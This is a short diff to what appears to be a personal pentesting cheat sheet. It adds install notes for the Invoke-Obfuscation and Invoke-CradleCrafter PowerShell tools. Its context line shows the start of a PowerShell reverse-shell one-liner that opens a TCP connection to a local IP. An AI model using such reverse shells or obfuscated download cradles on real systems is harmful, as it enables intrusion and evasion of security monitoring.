@@ -13,8 +13,10 @@ powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('192.168.0
 ===tools===
 WINDOWS:
 https://github.com/danielbohannon/Invoke-obfuscation
+(NOTE: download the whole project and run  "Unblock-File ./Invoke-Obfuscation.psd1" before
+running the download command in the unziped folder with all the files)
 
 https://github.com/danielbohannon/Invoke-CradleCrafter/blob/master/Invoke-CradleCrafter
-(NOTE: fix the import-module issue with this:
+(NOTE: fix the import-module issue with this method:
 https://stackoverflow.com/questions/6412921/powershell-import-module-doesnt-find-modules)
 
